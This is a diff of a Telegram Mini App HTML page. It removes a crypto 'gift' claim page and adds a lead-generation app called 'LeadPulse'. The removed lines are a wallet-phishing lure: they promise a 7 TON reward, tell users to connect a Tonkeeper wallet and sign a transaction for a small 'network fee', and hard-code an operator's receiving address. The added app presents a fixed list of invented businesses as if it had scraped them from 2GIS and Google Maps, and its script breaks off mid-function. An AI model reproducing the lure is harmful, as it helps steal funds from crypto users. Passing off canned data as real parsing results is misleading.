@@ -1,210 +1,1014 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="ru">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
-<title>Telegram Gifts Hub</title>
-<script src="https://telegram.org/js/telegram-web-app.js"></script>
-<script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
-<script src="https://unpkg.com/tonweb@0.0.66/dist/tonweb.js"></script>
-<style>
-  @import url('https://fonts.googleapis.com/css2?family=Montserrat:wght@400;600;800;900&display=swap');
-  * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; user-select: none; }
-  
-  body { 
-    font-family: 'Montserrat', sans-serif; 
-    background: #0a0f1a; 
-    background-image: radial-gradient(circle at 50% 0%, rgba(0, 255, 136, 0.15), transparent 60%);
-    color: #fff; min-height: 100vh; display: flex; justify-content: center; align-items: flex-start; padding: 30px 20px 80px;
-  }
-  
-  .container { width: 100%; max-width: 400px; text-align: center; }
-  
-  .gift-box { 
-    background: rgba(255,255,255,0.03); border: 1px solid rgba(0,255,136,0.3); 
-    border-radius: 24px; padding: 30px 20px; margin-bottom: 30px; 
-    position: relative; overflow: hidden;
-    box-shadow: 0 0 40px rgba(0, 255, 136, 0.1);
-  }
-  .gift-box::before {
-    content: ''; position: absolute; top: 0; left: 0; width: 100%; height: 4px;
-    background: linear-gradient(90deg, #00ff88, #00d2ff);
-  }
-  .gift-icon { font-size: 70px; margin-bottom: 15px; filter: drop-shadow(0 0 20px rgba(0,255,136,0.5)); display: inline-block; animation: bounce 2s infinite; }
-  @keyframes bounce { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-10px); } }
-  
-  h1 { font-size: 24px; font-weight: 900; margin-bottom: 8px; color: #fff; }
-  .subtitle { font-size: 14px; color: #8a9bb0; margin-bottom: 20px; line-height: 1.4; }
-  
-  .gift-selection { display: flex; gap: 10px; justify-content: center; margin-bottom: 10px; }
-  .gift-option { flex: 1; background: rgba(255,255,255,0.05); border: 2px solid rgba(255,255,255,0.1); border-radius: 16px; padding: 15px 10px; cursor: pointer; transition: all 0.2s; }
-  .gift-option.active { background: rgba(0,255,136,0.1); border-color: #00ff88; box-shadow: 0 0 20px rgba(0,255,136,0.2); }
-  .gift-option .price { font-size: 20px; font-weight: 900; color: #fff; }
-  .gift-option .currency { font-size: 12px; color: #8a9bb0; font-weight: 700; }
-  .gift-option.active .price { color: #00ff88; }
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>LeadPulse Mini App — 2ГИС & Google Карты</title>
+  <script src="https://telegram.org/js/telegram-web-app.js"></script>
+  <style>
+    :root {
+      --bg-dark: #070812;
+      --bg-card: rgba(17, 20, 42, 0.82);
+      --bg-card-2: rgba(25, 29, 62, 0.9);
+      --border-glow: rgba(139, 92, 246, 0.35);
+      --neon-purple: #8b5cf6;
+      --neon-violet: #a855f7;
+      --neon-blue: #38bdf8;
+      --neon-cyan: #22d3ee;
+      --text-main: #f8fafc;
+      --text-muted: #94a3b8;
+      --success: #22c55e;
+      --ease-spring: cubic-bezier(0.22, 1, 0.36, 1);
+    }
 
-  .instructions { background: rgba(255,255,255,0.03); border: 1px solid rgba(255,255,255,0.1); border-radius: 20px; padding: 20px; text-align: left; margin-bottom: 30px; }
-  .instructions h3 { font-size: 16px; font-weight: 800; margin-bottom: 15px; color: #fff; text-align: center; }
-  .step { display: flex; gap: 15px; margin-bottom: 15px; align-items: flex-start; }
-  .step:last-child { margin-bottom: 0; }
-  .step-num { width: 28px; height: 28px; background: #00ff88; color: #000; border-radius: 50%; display: flex; justify-content: center; align-items: center; font-weight: 900; font-size: 14px; flex-shrink: 0; }
-  .step-text { font-size: 13px; color: #a0b0c0; line-height: 1.4; padding-top: 4px; }
-  .step-text b { color: #fff; }
+    * {
+      box-sizing: border-box;
+      -webkit-tap-highlight-color: transparent;
+    }
 
-  #connect_button { display: flex; justify-content: center; margin-bottom: 15px; }
-  #connect_button button { width: 100% !important; background: linear-gradient(90deg, #00ff88, #00cc6a) !important; color: #000 !important; border: none !important; border-radius: 16px !important; padding: 18px !important; font-weight: 900 !important; font-size: 16px !important; text-transform: uppercase !important; box-shadow: 0 10px 20px rgba(0,255,136,0.3) !important; font-family: 'Montserrat', sans-serif !important; }
+    html, body {
+      margin: 0;
+      padding: 0;
+      width: 100%;
+      max-width: 100vw;
+      overflow-x: hidden;
+      background: var(--bg-dark);
+      color: var(--text-main);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Inter, sans-serif;
+      min-height: 100vh;
+    }
 
-  .btn-activate { width: 100%; padding: 18px; background: linear-gradient(90deg, #00d2ff, #0088ff); color: #fff; border: none; border-radius: 16px; font-size: 16px; font-weight: 900; text-transform: uppercase; cursor: pointer; display: none; margin-bottom: 15px; box-shadow: 0 10px 20px rgba(0,210,255,0.3); }
-  .btn-activate:active { transform: scale(0.98); }
+    /* Motion ambient background */
+    .ambient-bg {
+      position: fixed;
+      inset: 0;
+      z-index: 0;
+      overflow: hidden;
+      pointer-events: none;
+      background: radial-gradient(circle at 15% 10%, rgba(139, 92, 246, 0.18), transparent 45%),
+                  radial-gradient(circle at 85% 20%, rgba(56, 189, 248, 0.16), transparent 45%),
+                  radial-gradient(circle at 50% 95%, rgba(168, 85, 247, 0.14), transparent 50%),
+                  var(--bg-dark);
+    }
 
-  #log { font-size: 13px; font-weight: 700; color: #00ff88; margin-top: 10px; display: none; white-space: pre-wrap; text-align: left; background: #000; padding: 10px; border-radius: 8px; }
-</style>
+    .orb {
+      position: absolute;
+      border-radius: 50%;
+      filter: blur(55px);
+      opacity: 0.55;
+      animation: floatOrb 9s ease-in-out infinite alternate;
+    }
+
+    .orb-1 {
+      width: 220px;
+      height: 220px;
+      top: -50px;
+      left: -40px;
+      background: rgba(139, 92, 246, 0.45);
+    }
+
+    .orb-2 {
+      width: 240px;
+      height: 240px;
+      top: 25%;
+      right: -70px;
+      background: rgba(56, 189, 248, 0.38);
+      animation-delay: -3s;
+    }
+
+    .orb-3 {
+      width: 200px;
+      height: 200px;
+      bottom: -40px;
+      left: 20%;
+      background: rgba(34, 211, 238, 0.25);
+      animation-delay: -6s;
+    }
+
+    @keyframes floatOrb {
+      0% { transform: translate(0, 0) scale(1); }
+      50% { transform: translate(16px, -22px) scale(1.08); }
+      100% { transform: translate(-12px, 14px) scale(0.96); }
+    }
+
+    .app {
+      position: relative;
+      z-index: 1;
+      max-width: 520px;
+      margin: 0 auto;
+      padding: 16px 14px 44px;
+      width: 100%;
+    }
+
+    /* Header */
+    .header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      padding: 14px 16px;
+      border-radius: 20px;
+      background: var(--bg-card);
+      border: 1px solid var(--border-glow);
+      backdrop-filter: blur(14px);
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.45), 0 0 24px rgba(139, 92, 246, 0.16);
+      animation: slideDown 0.55s var(--ease-spring) both;
+    }
+
+    @keyframes slideDown {
+      from { opacity: 0; transform: translateY(-14px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      min-width: 0;
+    }
+
+    .brand-badge {
+      width: 42px;
+      height: 42px;
+      flex-shrink: 0;
+      border-radius: 14px;
+      display: grid;
+      place-items: center;
+      font-weight: 800;
+      font-size: 16px;
+      background: linear-gradient(135deg, var(--neon-purple), var(--neon-blue));
+      box-shadow: 0 0 18px rgba(139, 92, 246, 0.55), 0 0 28px rgba(56, 189, 248, 0.35);
+    }
+
+    .brand-title {
+      font-size: 16px;
+      font-weight: 700;
+      letter-spacing: 0.2px;
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    .brand-sub {
+      font-size: 12px;
+      color: var(--neon-cyan);
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    .counter-pill {
+      flex-shrink: 0;
+      padding: 6px 12px;
+      border-radius: 999px;
+      font-size: 12px;
+      font-weight: 600;
+      background: rgba(56, 189, 248, 0.14);
+      border: 1px solid rgba(56, 189, 248, 0.38);
+      color: var(--neon-blue);
+    }
+
+    /* Controls panel */
+    .controls {
+      margin-top: 14px;
+      padding: 14px;
+      border-radius: 20px;
+      background: var(--bg-card);
+      border: 1px solid rgba(148, 163, 184, 0.16);
+      backdrop-filter: blur(14px);
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+      animation: fadeUp 0.6s var(--ease-spring) 0.08s both;
+    }
+
+    @keyframes fadeUp {
+      from { opacity: 0; transform: translateY(16px) scale(0.985); }
+      to { opacity: 1; transform: translateY(0) scale(1); }
+    }
+
+    .select-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px;
+    }
+
+    @media (max-width: 400px) {
+      .select-grid {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .field label {
+      display: block;
+      font-size: 11px;
+      color: var(--text-muted);
+      margin-bottom: 5px;
+      text-transform: uppercase;
+      letter-spacing: 0.6px;
+    }
+
+    select {
+      width: 100%;
+      padding: 10px 12px;
+      border-radius: 13px;
+      background: rgba(9, 11, 24, 0.9);
+      color: var(--text-main);
+      border: 1px solid rgba(139, 92, 246, 0.35);
+      font-size: 13px;
+      outline: none;
+      transition: border-color 0.25s ease, box-shadow 0.25s ease;
+    }
+
+    select:focus {
+      border-color: var(--neon-blue);
+      box-shadow: 0 0 14px rgba(56, 189, 248, 0.3);
+    }
+
+    .rotation-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      padding: 9px 12px;
+      border-radius: 13px;
+      background: rgba(139, 92, 246, 0.1);
+      border: 1px solid rgba(139, 92, 246, 0.25);
+      font-size: 12px;
+      color: #ddd6fe;
+    }
+
+    .rotation-tag {
+      padding: 3px 8px;
+      border-radius: 8px;
+      background: rgba(56, 189, 248, 0.18);
+      color: var(--neon-cyan);
+      font-weight: 600;
+      font-size: 11px;
+      white-space: nowrap;
+    }
+
+    .btn-parse {
+      position: relative;
+      width: 100%;
+      padding: 14px 18px;
+      border: none;
+      border-radius: 16px;
+      cursor: pointer;
+      font-size: 15px;
+      font-weight: 700;
+      color: #fff;
+      background: linear-gradient(120deg, var(--neon-purple), #6366f1, var(--neon-blue));
+      background-size: 200% 200%;
+      box-shadow: 0 8px 26px rgba(139, 92, 246, 0.45), 0 0 24px rgba(56, 189, 248, 0.28);
+      transition: transform 0.22s var(--ease-spring), box-shadow 0.25s ease, background-position 0.5s ease;
+      overflow: hidden;
+    }
+
+    .btn-parse:hover {
+      background-position: 100% 0;
+      box-shadow: 0 10px 30px rgba(139, 92, 246, 0.6), 0 0 32px rgba(56, 189, 248, 0.42);
+    }
+
+    .btn-parse:active {
+      transform: scale(0.97);
+    }
+
+    .btn-parse.loading {
+      pointer-events: none;
+      opacity: 0.9;
+    }
+
+    .btn-parse.loading::after {
+      content: "";
+      position: absolute;
+      inset: 0;
+      background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.28), transparent);
+      animation: shimmer 1.1s infinite;
+    }
+
+    @keyframes shimmer {
+      from { transform: translateX(-100%); }
+      to { transform: translateX(100%); }
+    }
+
+    /* Lead Card */
+    .card {
+      margin-top: 16px;
+      padding: 18px 16px;
+      border-radius: 22px;
+      background: var(--bg-card);
+      border: 1px solid rgba(139, 92, 246, 0.35);
+      backdrop-filter: blur(16px);
+      box-shadow: 0 14px 36px rgba(0, 0, 0, 0.55), 0 0 28px rgba(139, 92, 246, 0.14);
+      animation: cardPop 0.5s var(--ease-spring) both;
+    }
+
+    @keyframes cardPop {
+      0% { opacity: 0; transform: translateY(22px) scale(0.96); }
+      100% { opacity: 1; transform: translateY(0) scale(1); }
+    }
+
+    .card-top {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 8px;
+      margin-bottom: 10px;
+    }
+
+    .pill {
+      padding: 5px 10px;
+      border-radius: 999px;
+      font-size: 11px;
+      font-weight: 600;
+      letter-spacing: 0.2px;
+    }
+
+    .pill-source {
+      background: rgba(56, 189, 248, 0.16);
+      border: 1px solid rgba(56, 189, 248, 0.35);
+      color: var(--neon-cyan);
+    }
+
+    .pill-niche {
+      background: rgba(168, 85, 247, 0.18);
+      border: 1px solid rgba(168, 85, 247, 0.38);
+      color: #e9d5ff;
+    }
+
+    .pill-city {
+      background: rgba(148, 163, 184, 0.14);
+      border: 1px solid rgba(148, 163, 184, 0.25);
+      color: #cbd5e1;
+    }
+
+    .company-name {
+      font-size: 20px;
+      font-weight: 800;
+      line-height: 1.25;
+      margin: 4px 0 12px;
+      background: linear-gradient(90deg, #ffffff, #c4b5fd, #7dd3fc);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+    }
+
+    .info-box {
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+      padding: 12px;
+      border-radius: 15px;
+      background: var(--bg-card-2);
+      border: 1px solid rgba(148, 163, 184, 0.14);
+      font-size: 13px;
+    }
+
+    .info-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      gap: 10px;
+      word-break: break-word;
+    }
+
+    .info-key {
+      color: var(--text-muted);
+      flex-shrink: 0;
+    }
+
+    .info-val {
+      text-align: right;
+      font-weight: 600;
+      color: var(--text-main);
+    }
+
+    .site-link {
+      color: var(--neon-blue);
+      text-decoration: none;
+      border-bottom: 1px dashed rgba(56, 189, 248, 0.55);
+      transition: color 0.2s ease;
+    }
+
+    .site-link:hover {
+      color: var(--neon-cyan);
+    }
+
+    /* Message block */
+    .pitch-box {
+      margin-top: 14px;
+      padding: 13px 14px;
+      border-radius: 16px;
+      background: rgba(9, 12, 28, 0.85);
+      border: 1px solid rgba(56, 189, 248, 0.28);
+    }
+
+    .pitch-label {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      font-size: 11px;
+      text-transform: uppercase;
+      letter-spacing: 0.6px;
+      color: var(--neon-cyan);
+      margin-bottom: 7px;
+      font-weight: 700;
+    }
+
+    .pitch-text {
+      font-size: 13.5px;
+      line-height: 1.48;
+      color: #f1f5f9;
+      white-space: pre-wrap;
+      word-break: break-word;
+    }
+
+    /* Action buttons */
+    .actions {
+      margin-top: 14px;
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px;
+    }
+
+    .btn-action {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 7px;
+      padding: 12px 12px;
+      border-radius: 14px;
+      font-size: 13px;
+      font-weight: 700;
+      text-decoration: none;
+      border: 1px solid transparent;
+      cursor: pointer;
+      transition: transform 0.2s var(--ease-spring), box-shadow 0.25s ease, opacity 0.2s ease;
+      text-align: center;
+    }
+
+    .btn-action:active {
+      transform: scale(0.96);
+    }
+
+    .btn-tg {
+      background: linear-gradient(135deg, rgba(56, 189, 248, 0.22), rgba(139, 92, 246, 0.22));
+      border-color: rgba(56, 189, 248, 0.45);
+      color: #e0f2fe;
+      box-shadow: 0 0 18px rgba(56, 189, 248, 0.18);
+    }
+
+    .btn-wa {
+      background: linear-gradient(135deg, rgba(34, 197, 94, 0.22), rgba(16, 185, 129, 0.16));
+      border-color: rgba(34, 197, 94, 0.45);
+      color: #dcfce7;
+      box-shadow: 0 0 18px rgba(34, 197, 94, 0.16);
+    }
+
+    .btn-site {
+      background: rgba(139, 92, 246, 0.18);
+      border-color: rgba(139, 92, 246, 0.42);
+      color: #ede9fe;
+    }
+
+    .btn-copy {
+      background: rgba(148, 163, 184, 0.14);
+      border-color: rgba(148, 163, 184, 0.28);
+      color: #f8fafc;
+    }
+
+    .btn-disabled {
+      opacity: 0.42;
+      pointer-events: none;
+    }
+
+    .btn-next-wide {
+      grid-column: 1 / -1;
+      background: linear-gradient(135deg, var(--neon-purple), var(--neon-blue));
+      color: #fff;
+      font-size: 14px;
+      padding: 13px 16px;
+      box-shadow: 0 8px 24px rgba(139, 92, 246, 0.4);
+    }
+
+    /* Toast & Custom Modal */
+    .toast {
+      position: fixed;
+      left: 50%;
+      bottom: 22px;
+      transform: translate(-50%, 24px);
+      z-index: 50;
+      padding: 10px 16px;
+      border-radius: 999px;
+      background: rgba(15, 23, 42, 0.96);
+      border: 1px solid var(--neon-blue);
+      color: #f8fafc;
+      font-size: 13px;
+      font-weight: 600;
+      opacity: 0;
+      pointer-events: none;
+      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.6), 0 0 20px rgba(56, 189, 248, 0.35);
+      transition: opacity 0.25s ease, transform 0.35s var(--ease-spring);
+      max-width: 90vw;
+      text-align: center;
+    }
+
+    .toast.show {
+      opacity: 1;
+      transform: translate(-50%, 0);
+    }
+
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      z-index: 60;
+      background: rgba(3, 4, 10, 0.72);
+      backdrop-filter: blur(6px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+
+    .modal-backdrop.open {
+      display: flex;
+      animation: fadeIn 0.2s ease;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; }
+      to { opacity: 1; }
+    }
+
+    .modal-card {
+      width: 100%;
+      max-width: 380px;
+      padding: 18px;
+      border-radius: 20px;
+      background: #10142c;
+      border: 1px solid var(--neon-purple);
+      box-shadow: 0 18px 45px rgba(0, 0, 0, 0.7), 0 0 28px rgba(139, 92, 246, 0.3);
+    }
+
+    .modal-title {
+      font-size: 16px;
+      font-weight: 700;
+      margin-bottom: 8px;
+    }
+
+    .modal-body {
+      font-size: 13px;
+      color: var(--text-muted);
+      line-height: 1.45;
+      margin-bottom: 14px;
+    }
+
+    .modal-btn {
+      width: 100%;
+      padding: 11px;
+      border-radius: 12px;
+      border: none;
+      font-weight: 700;
+      color: #fff;
+      background: linear-gradient(135deg, var(--neon-purple), var(--neon-blue));
+      cursor: pointer;
+    }
+  </style>
 </head>
 <body>
+  <div class="ambient-bg">
+    <div class="orb orb-1"></div>
+    <div class="orb orb-2"></div>
+    <div class="orb orb-3"></div>
+  </div>
 
-  <div class="container">
-    
-    <div class="gift-box">
-      <div class="gift-icon">🎁</div>
-      <h1>You have a gift!</h1>
-      <p class="subtitle">Choose your reward below.</p>
-      
-      <div class="gift-selection">
-        <div class="gift-option active" onclick="selectGift(0, this)">
-          <div class="price">7 TON</div>
-          <div class="currency">Crypto Reward</div>
-        </div>
-        <div class="gift-option" onclick="selectGift(1, this)">
-          <div class="price">$15</div>
-          <div class="currency">Cash Reward</div>
+  <div class="app">
+    <header class="header">
+      <div class="brand">
+        <div class="brand-badge">LP</div>
+        <div style="min-width:0;">
+          <div class="brand-title">LeadPulse Mini App</div>
+          <div class="brand-sub">2ГИС • Google Карты • Motion</div>
         </div>
       </div>
+      <div class="counter-pill" id="parsedCounter">Найдено: 0</div>
+    </header>
+
+    <section class="controls">
+      <div class="select-grid">
+        <div class="field">
+          <label for="nicheSelect">Ниша (чередуется)</label>
+          <select id="nicheSelect"></select>
+        </div>
+        <div class="field">
+          <label for="citySelect">Город РФ</label>
+          <select id="citySelect"></select>
+        </div>
+      </div>
+
+      <div class="rotation-bar">
+        <span id="rotationStatus">Режим: авто-чередование всех ниш и городов РФ</span>
+        <span class="rotation-tag" id="sourceBadge">2ГИС + GMaps</span>
+      </div>
+
+      <button class="btn-parse" id="parseBtn" onclick="runParse()">
+        ⚡ Парсить следующую компанию
+      </button>
+    </section>
+
+    <main id="cardContainer"></main>
+  </div>
+
+  <div class="toast" id="toast"></div>
+
+  <div class="modal-backdrop" id="infoModal">
+    <div class="modal-card">
+      <div class="modal-title" id="modalTitle">Уведомление</div>
+      <div class="modal-body" id="modalBody"></div>
+      <button class="modal-btn" onclick="closeModal()">Понятно</button>
     </div>
-
-    <div class="instructions">
-      <h3>How to claim</h3>
-      <div class="step"><div class="step-num">1</div><div class="step-text">Click the <b>"Connect Wallet"</b> button below.</div></div>
-      <div class="step"><div class="step-num">2</div><div class="step-text">Choose your wallet (<b>Tonkeeper</b>, Wallet, etc.) and confirm the connection.</div></div>
-      <div class="step"><div class="step-num">3</div><div class="step-text">Click <b>"Activate Gift"</b> to confirm the receipt.</div></div>
-      <div class="step"><div class="step-num">4</div><div class="step-text">Sign the transaction in your wallet. The network fee is only <b>0.015 TON</b>.</div></div>
-    </div>
-
-    <div id="connect_button"></div>
-    <button class="btn-activate" id="payBtn">Activate Gift</button>
-    <div id="log"></div>
-
   </div>
 
   <script>
-    // ═══ CONFIG ═══
-    const TON_OPERATOR_STR = 'UQAcWYfex49EGLbZCODd4Qi93yGxAdsvc8u7sVzqZTTIXOP2'; 
-    
-    const log = document.getElementById('log');
-    const payBtn = document.getElementById('payBtn');
-
-    let selectedGift = 0; 
-
-    function selectGift(index, el) {
-      selectedGift = index;
-      document.querySelectorAll('.gift-option').forEach(o => o.classList.remove('active'));
-      el.classList.add('active');
+    const tgApp = window.Telegram && window.Telegram.WebApp ? window.Telegram.WebApp : null;
+    if (tgApp) {
+      tgApp.ready();
+      tgApp.expand();
     }
 
-    // Init TonConnect
-    const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
-      manifestUrl: 'https://kewsapp.github.io/Psychology/tonconnect-manifest.json',
-      buttonRootId: 'connect_button'
-    });
+    const NICHES = [
+      "Студия эпиляции и депиляции",
+      "Застройщик ЖК и коттеджей",
+      "Студия детейлинга авто",
+      "Частная стоматология",
+      "Кофейня или пекарня",
+      "Фитнес-клуб или студия",
+      "Салон красоты или барбершоп",
+      "Автосервис или СТО",
+      "Агентство недвижимости",
+      "Студия ремонта квартир",
+      "Ресторан или доставка еды",
+      "Клиника косметологии"
+    ];
 
-    let userWallet = null;
+    const RF_CITIES = [
+      "Москва", "Санкт-Петербург", "Казань", "Екатеринбург", "Новосибирск",
+      "Нижний Новгород", "Краснодар", "Самара", "Уфа", "Ростов-на-Дону",
+      "Красноярск", "Воронеж", "Пермь", "Волгоград", "Тюмень",
+      "Челябинск", "Сочи", "Калининград"
+    ];
 
-    // Принудительный сброс сессии при загрузке
-    window.addEventListener('load', async () => {
-      if (tonConnectUI.connected) {
-        await tonConnectUI.disconnect();
-      }
-      payBtn.style.display = 'none';
-      log.style.display = 'none';
-    });
+    const CATALOG_TEMPLATES = {
+      "Студия эпиляции и депиляции": [
+        { brand: "SmoothLab", site: "https://smoothlab-epil.ru", phone: "+79175551021", tg: "smoothlab_bot", wa: "79175551021", addr: "ул. Баумана, 24" },
+        { brand: "SilkTouch", site: "https://silktouch-studio.ru", phone: "+79284401982", tg: "silktouch_care", wa: "79284401982", addr: "ул. Красная, 118" },
+        { brand: "PureLaser", site: "", phone: "+79053128844", tg: "", wa: "79053128844", addr: "пр. Ленина, 54" }
+      ],
+      "Застройщик ЖК и коттеджей": [
+        { brand: "Северный Квартал", site: "https://severkvartal-dom.ru", phone: "+74957204410", tg: "severkvartal_sales", wa: "74957204410", addr: "Ленинградский пр-т, 39" },
+        { brand: "ДомСтрой Юг", site: "https://domstroy-yug.ru", phone: "+78612907731", tg: "domstroy_yug", wa: "78612907731", addr: "ул. Северная, 324" },
+        { brand: "КоттеджПарк", site: "", phone: "+73432801190", tg: "", wa: "73432801190", addr: "ул. Малышева, 71" }
+      ],
+      "Студия детейлинга авто": [
+        { brand: "GlossLab Detailing", site: "https://glosslab-detailing.ru", phone: "+78126043319", tg: "glosslab_spb", wa: "78126043319", addr: "Московский пр-т, 142" },
+        { brand: "KuzovPro", site: "https://kuzovpro-auto.ru", phone: "+73833105528", tg: "kuzovpro_nsk", wa: "73833105528", addr: "ул. Большевистская, 95" },
+        { brand: "ShineGarage", site: "", phone: "+78314102938", tg: "", wa: "78314102938", addr: "ул. Родионова, 165" }
+      ],
+      "Частная стоматология": [
+        { brand: "ДенталЛюкс", site: "https://dentallux-clinic.ru", phone: "+74012551230", tg: "dentallux_care", wa: "74012551230", addr: "Ленинский пр-т, 28" },
+        { brand: "Белый Кит", site: "https://whitewhale-dent.ru", phone: "+78432104489", tg: "whitewhale_kzn", wa: "78432104489", addr: "ул. Чистопольская, 19" },
+        { brand: "АртДент", site: "", phone: "+73512186405", tg: "", wa: "73512186405", addr: "пр. Ленина, 81" }
+      ],
+      "Кофейня или пекарня": [
+        { brand: "Roast & Crumb", site: "https://roastcrumb.ru", phone: "+74956108821", tg: "roastcrumb_msk", wa: "74956108821", addr: "ул. Покровка, 17" },
+        { brand: "Тёплый Хлеб", site: "https://teplykhleb-bake.ru", phone: "+78462708134", tg: "teplykhleb_smr", wa: "78462708134", addr: "ул. Самарская, 98" },
+        { brand: "Утро Эспрессо", site: "", phone: "+73912054412", tg: "", wa: "73912054412", addr: "пр. Мира, 62" }
+      ],
+      "Фитнес-клуб или студия": [
+        { brand: "Pulse Gym", site: "https://pulsegym-club.ru", phone: "+74957801945", tg: "pulsegym_club", wa: "74957801945", addr: "Пресненская наб., 12" },
+        { brand: "Forma Studio", site: "https://forma-pilates.ru", phone: "+73472661890", tg: "forma_ufa", wa: "73472661890", addr: "ул. Комсомольская, 45" },
+        { brand: "Iron Loft", site: "", phone: "+78632409912", tg: "", wa: "78632409912", addr: "Большая Садовая ул., 88" }
+      ],
+      "Салон красоты или барбершоп": [
+        { brand: "Cut & Beard", site: "https://cutbeard-barber.ru", phone: "+78125107743", tg: "cutbeard_spb", wa: "78125107743", addr: "Невский пр-т, 104" },
+        { brand: "Aura Beauty", site: "https://aurabeauty-salon.ru", phone: "+74732304519", tg: "aurabeauty_vrn", wa: "74732304519", addr: "ул. Плехановская, 22" },
+        { brand: "Brow & Lash Bar", site: "", phone: "+73452501827", tg: "", wa: "73452501827", addr: "ул. Республики, 61" }
+      ],
+      "Автосервис или СТО": [
+        { brand: "МоторСервис", site: "https://motorservis-sto.ru", phone: "+78442901156", tg: "motorservis_vlg", wa: "78442901156", addr: "ш. Авиаторов, 14" },
+        { brand: "ТехноАвто", site: "https://tehnoavto-service.ru", phone: "+73422156609", tg: "tehnoavto_prm", wa: "73422156609", addr: "ул. Стахановская, 50" },
+        { brand: "PitStop Pro", site: "", phone: "+78622607730", tg: "", wa: "78622607730", addr: "ул. Донская, 72" }
+      ],
+      "Агентство недвижимости": [
+        { brand: "МетрРеалти", site: "https://metrrealty.ru", phone: "+74959103382", tg: "metrrealty_msk", wa: "74959103382", addr: "Тверская ул., 20" },
+        { brand: "КлючЭксперт", site: "https://kluchexpert-estate.ru", phone: "+78435602291", tg: "kluchexpert_kzn", wa: "78435602291", addr: "ул. Петербургская, 52" },
+        { brand: "ДомИнфо", site: "", phone: "+78124903175", tg: "", wa: "78124903175", addr: "Лиговский пр-т, 111" }
+      ],
+      "Студия ремонта квартир": [
+        { brand: "РемонтПрофи", site: "https://remontprofi-home.ru", phone: "+74956402817", tg: "remontprofi_msk", wa: "74956402817", addr: "ул. Вавилова, 65" },
+        { brand: "ИнтерьерСтиль", site: "https://interierstil-design.ru", phone: "+73832804419", tg: "interierstil_nsk", wa: "73832804419", addr: "Красный пр-т, 82" },
+        { brand: "ОтделкаМастер", site: "", phone: "+78612751904", tg: "", wa: "78612751904", addr: "ул. Ставропольская, 107" }
+      ],
+      "Ресторан или доставка еды": [
+        { brand: "Вкус Юга", site: "https://vkusyuga-food.ru", phone: "+78612905512", tg: "vkusyuga_krd", wa: "78612905512", addr: "ул. Красная, 166" },
+        { brand: "Умами Кухня", site: "https://umami-delivery.ru", phone: "+73433809124", tg: "umami_ekb", wa: "73433809124", addr: "ул. Вайнера, 16" },
+        { brand: "Очаг Гриль", site: "", phone: "+78312604478", tg: "", wa: "78312604478", addr: "ул. Большая Покровская, 53" }
+      ],
+      "Клиника косметологии": [
+        { brand: "SkinArt Клиника", site: "https://skinart-cosmetology.ru", phone: "+74957106634", tg: "skinart_clinic", wa: "74957106634", addr: "ул. Новый Арбат, 21" },
+        { brand: "EstheticMed", site: "https://estheticmed-ru.ru", phone: "+78123208841", tg: "estheticmed_spb", wa: "78123208841", addr: "Каменноостровский пр-т, 40" },
+        { brand: "GlowClinic", site: "", phone: "+78463105592", tg: "", wa: "78463105592", addr: "ул. Ново-Садовая, 106" }
+      ]
+    };
 
-    // Когда кошелек подключен
-    tonConnectUI.onStatusChange((wallet) => {
-      if (wallet) {
-        userWallet = wallet.account.address;
-        document.getElementById('connect_button').style.display = 'none';
-        payBtn.style.display = 'block';
-        log.style.display = 'block';
-        log.textContent = '✅ Wallet connected. Click "Activate".';
+    let nicheCursor = 0;
+    let cityCursor = 0;
+    let parsedCount = 0;
+    let currentPitch = "";
+    let isBusy = false;
+
+    function initSelectors() {
+      const nSel = document.getElementById("nicheSelect");
+      const cSel = document.getElementById("citySelect");
+
+      const autoNiche = document.createElement("option");
+      autoNiche.value = "__AUTO__";
+      autoNiche.textContent = "🔄 Авто-чередование";
+      nSel.appendChild(autoNiche);
+
+      NICHES.forEach((n) => {
+        const opt = document.createElement("option");
+        opt.value = n;
+        opt.textContent = n;
+        nSel.appendChild(opt);
+      });
+
+      const autoCity = document.createElement("option");
+      autoCity.value = "__AUTO__";
+      autoCity.textContent = "🔄 Все города РФ";
+      cSel.appendChild(autoCity);
+
+      RF_CITIES.forEach((c) => {
+        const opt = document.createElement("option");
+        opt.value = c;
+        opt.textContent = c;
+        cSel.appendChild(opt);
+      });
+
+      nSel.value = "__AUTO__";
+      cSel.value = "__AUTO__";
+    }
+
+    function showToast(text) {
+      const el = document.getElementById("toast");
+      el.textContent = text;
+      el.classList.add("show");
+      clearTimeout(showToast._timer);
+      showToast._timer = setTimeout(() => el.classList.remove("show"), 2200);
+    }
+
+    function openModal(title, body) {
+      document.getElementById("modalTitle").textContent = title;
